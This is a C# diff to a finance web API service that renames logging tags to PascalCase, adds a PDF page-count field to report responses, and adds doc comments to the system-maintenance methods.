@@ -5381,7 +5406,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            LoggingTask("getReportStore", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            LoggingTask("GetReportStore", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -5452,7 +5477,9 @@ namespace RollsMary.WebAPI.Finance.Info {
                     string _token = _webApiInfo.GenToken(_strExtend);
 
                     byte[] _rtnArr = _reportInfo.GetActiveReport(_token);
-                    _rp.RtnArr = (_rtnArr == null || PdfPageCount(_rtnArr) == 0) ? new byte[0] : _rtnArr;
+                    int? _pageCount = PdfPageCount(_rtnArr);
+                    _rp.RtnArr = (_rtnArr == null || _pageCount == 0) ? new byte[0] : _rtnArr;
+                    _rp.PageCount = _pageCount;
 
                     //System.IO.File.WriteAllBytes(@"D:\temp\GetReportRollingSummary.pdf", _rp.RtnArr); //For Testing
 
@@ -5462,7 +5489,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            LoggingTask("getReportRollingSummary", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            LoggingTask("GetReportRollingSummary", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -5509,7 +5536,9 @@ namespace RollsMary.WebAPI.Finance.Info {
                     string _token = _webApiInfo.GenToken(_strExtend);
 
                     byte[] _rtnArr = _reportInfo.GetActiveReport(_token);
-                    _rp.RtnArr = (_rtnArr == null || PdfPageCount(_rtnArr) == 0) ? new byte[0] : _rtnArr;
+                    int? _pageCount = PdfPageCount(_rtnArr);
+                    _rp.RtnArr = (_rtnArr == null || _pageCount == 0) ? new byte[0] : _rtnArr;
+                    _rp.PageCount = _pageCount;
 
                     //System.IO.File.WriteAllBytes(@"D:\temp\GetReportRollingDetail.pdf", _rp.RtnArr); //For Testing
 
@@ -5519,7 +5548,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            LoggingTask("getReportRollingDetail", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            LoggingTask("GetReportRollingDetail", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -5562,8 +5591,9 @@ namespace RollsMary.WebAPI.Finance.Info {
                 string _token = _webApiInfo.GenToken(_strExtend);
 
                 byte[] _rtnArr = _reportInfo.GetActiveReport(_token);
-                _rp.RtnArr = (_rtnArr == null || PdfPageCount(_rtnArr) == 0) ? new byte[0] : _rtnArr;
-
+                int? _pageCount = PdfPageCount(_rtnArr);
+                _rp.RtnArr = (_rtnArr == null || _pageCount == 0) ? new byte[0] : _rtnArr;
+                _rp.PageCount = _pageCount;
 
                 //System.IO.File.WriteAllBytes(@"D:\temp\GetReportExpense.pdf", _rp.RtnArr); //For Testing
 
@@ -5676,10 +5706,18 @@ namespace RollsMary.WebAPI.Finance.Info {
                             string _token = _webApiInfo.GenToken(_strExtend);
 
                             byte[] _rtnArr = _reportInfo.GetActiveReport(_token);
-                            _rp.RtnArr = (_rtnArr == null || PdfPageCount(_rtnArr) == 0) ? new byte[0] : _rtnArr;
+                            int? _pageCount = PdfPageCount(_rtnArr);
+                            _rp.RtnArr = (_rtnArr == null || _pageCount == 0) ? new byte[0] : _rtnArr;
+                            _rp.PageCount = _pageCount;
 
                         } else {
-                            _rp.RtnArr = _salaryRtn.wFileData.ToArray();
+
+                            byte[] _rtnArr = _salaryRtn.wFileData.ToArray();
+
+                            int? _pageCount = PdfPageCount(_rtnArr);
+                            _rp.RtnArr = (_rtnArr == null || _pageCount == 0) ? new byte[0] : _rtnArr;
+                            _rp.PageCount = _pageCount;
+
                         }
 
                         //System.IO.File.WriteAllBytes(@"D:\temp\GetReportCommission.pdf", _rp.RtnArr); //For Testing
@@ -5690,7 +5728,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            LoggingTask("getReportCommission", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            LoggingTask("GetReportCommission", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -5775,7 +5813,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            LoggingTask("sendReportMessage", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            LoggingTask("SendReportMessage", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -5846,7 +5884,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            LoggingTask("sendReport", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            LoggingTask("SendReport", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -5892,7 +5930,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                     _errMsg = _ex.Message;
                 }
             }
-            Logging("getAgentTelList", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("GetAgentTelList", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -6013,7 +6051,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            Logging("setAgentTel", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("SetAgentTel", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -6227,7 +6265,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                     _errMsg = _ex.Message;
                 }
             }
-            Logging("getTelLoginDeviceList", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("GetTelLoginDeviceList", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -6265,7 +6303,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                     _errMsg = _ex.Message;
                 }
             }
-            Logging("getAgentTelLoginDeviceList", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("GetAgentTelLoginDeviceList", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -6371,7 +6409,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                     _errMsg = _ex.Message;
                 }
             }
-            Logging("getAccountInfoSetting", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("GetAccountInfoSetting", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -6494,7 +6532,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            Logging("getCageDetails", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("GetCageDetails", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -6537,7 +6575,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            Logging("cageLogin", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("CageLogin", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -6658,7 +6696,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 _errMsg = _ex.Message;
             }
 
-            Logging("getAgentTypeList", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("GetAgentTypeList", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -6696,7 +6734,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            Logging("cageLoginEncrypted", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("CageLoginEncrypted", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -6821,7 +6859,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            Logging("getPost", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("GetPost", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -6883,7 +6921,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            Logging("getPopupPost", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("GetPopupPost", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -6948,7 +6986,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            Logging("getPopupDetail", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("GetPopupDetail", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -7002,7 +7040,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                     _errMsg = _ex.Message;
                 }
             }
-            Logging("sharePost", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("SharePost", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -7054,7 +7092,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            Logging("likePost", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("LikePost", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -7104,7 +7142,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                     _errMsg = _ex.Message;
                 }
             }
-            Logging("unlikePost", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("UnlikePost", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -7165,7 +7203,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            Logging("agentGetChatUserList", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("AgentGetChatUserList", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -7231,7 +7269,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            Logging("agentFollowGetChatUserList", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("AgentFollowGetChatUserList", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -7286,7 +7324,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            Logging("agentFollowChatLogin", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("AgentFollowChatLogin", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -7346,7 +7384,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            Logging("agentChatLogin", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("AgentChatLogin", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -7405,7 +7443,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            Logging("agentFollowGetChatUserInfo", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("AgentFollowGetChatUserInfo", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -7455,7 +7493,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            Logging("agentFollowGetSelfInfo", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("AgentFollowGetSelfInfo", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
@@ -7512,13 +7550,18 @@ namespace RollsMary.WebAPI.Finance.Info {
                 }
             }
 
-            Logging("agentFollowGetUserAgentList", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("AgentFollowGetUserAgentList", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
         #endregion
 
         #region 21.1 系統維護-獲取維護詳情
+        /// <summary>
+        /// 15.18 [BO] Cage Login with encrypted password 帳房登入密碼加密版
+        /// </summary>
+        /// <param name="pRt"></param>
+        /// <returns></returns>
         public GetSystemMaintenanceRp GetSystemMaintenance(GetSystemMaintenanceRt pRt) {
             GetSystemMaintenanceRp _rp = new GetSystemMaintenanceRp();
             DateTime _now = DateTime.UtcNow;
@@ -7541,13 +7584,18 @@ namespace RollsMary.WebAPI.Finance.Info {
                 _errMsg = _ex.Message;
             }
 
-            Logging("maintenance", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("GetSystemMaintenance", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
         #endregion
 
         #region 21.2 系統維護-維護設定
+        /// <summary>
+        /// 21.2 [BO] Set System Maintenance 系統維護-維護設定
+        /// </summary>
+        /// <param name="pRt"></param>
+        /// <returns></returns>
         public SetSystemMaintenanceRp SetSystemMaintenance(SetSystemMaintenanceRt pRt) {
             SetSystemMaintenanceRp _rp = new SetSystemMaintenanceRp();
             DateTime _now = DateTime.UtcNow;
@@ -7565,7 +7613,7 @@ namespace RollsMary.WebAPI.Finance.Info {
                 _errMsg = _ex.Message;
             }
 
-            Logging("maintenance", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
+            Logging("SetSystemMaintenance", _now, JsonConvert.SerializeObject(pRt), JsonConvert.SerializeObject(_rp), _errCode == 0 ? 200 : 400, 0, "", _errCode, _errMsg);
             InspectError(_errCode, _errMsg);
             return _rp;
         }
